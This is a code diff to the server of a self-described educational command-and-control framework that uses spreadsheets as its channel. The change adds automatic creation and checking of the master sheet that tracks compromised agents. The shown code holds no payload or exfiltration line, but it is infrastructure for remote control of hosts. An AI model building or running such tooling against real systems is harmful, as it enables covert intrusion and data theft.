@@ -18,6 +18,7 @@ from common.config import (
 )
 from common.utils import get_timestamp, generate_task_id
 from common.sheet_manager import MasterSheetManager
+from common.master_setup import auto_setup_master
 from agent_session import AgentSession
 from file_reconstructor import FileReconstructor
 
@@ -26,10 +27,34 @@ class C2Server:
     """Main C2 server controller"""
 
     def __init__(self):
-        self.master_manager = MasterSheetManager(C2_CREDENTIALS, MASTER_SHEET_ID)
+        # Auto-setup master sheet if needed
+        self.master_sheet_id = self._ensure_master_sheet()
+
+        self.master_manager = MasterSheetManager(C2_CREDENTIALS, self.master_sheet_id)
         self.file_reconstructor = FileReconstructor()
         self.active_agents = {}  # agent_id -> AgentSession
         self.running = False
+
+    def _ensure_master_sheet(self):
+        """Ensure master sheet exists, create if needed"""
+        global MASTER_SHEET_ID
+
+        if MASTER_SHEET_ID is None:
+            print("[*] No master sheet configured - auto-creating...")
+            MASTER_SHEET_ID = auto_setup_master()
+            return MASTER_SHEET_ID
+
+        # Verify existing sheet is accessible
+        try:
+            test_manager = MasterSheetManager(C2_CREDENTIALS, MASTER_SHEET_ID)
+            test_manager.get_all_agents()
+            print(f"[+] Using existing master sheet: {MASTER_SHEET_ID}")
+            return MASTER_SHEET_ID
+        except Exception as e:
+            print(f"[!] Existing master sheet not accessible: {e}")
+            print(f"[*] Creating new master sheet...")
+            MASTER_SHEET_ID = auto_setup_master()
+            return MASTER_SHEET_ID
 
     def discover_agents(self):
         """Poll master sheet for registered agents"""
@@ -168,7 +193,7 @@ class C2Server:
         print("=" * 80)
         print("    AptSheet C2 Server - Educational Framework")
         print("=" * 80)
-        print(f"\n[*] Master Sheet ID: {MASTER_SHEET_ID}")
+        print(f"\n[*] Master Sheet ID: {self.master_sheet_id}")
         print(f"[*] Master poll interval: {MASTER_POLL_INTERVAL}s")
         print(f"[*] Agent monitor interval: {AGENT_MONITOR_INTERVAL}s")
         print("\n[*] Monitoring for agents...\n")
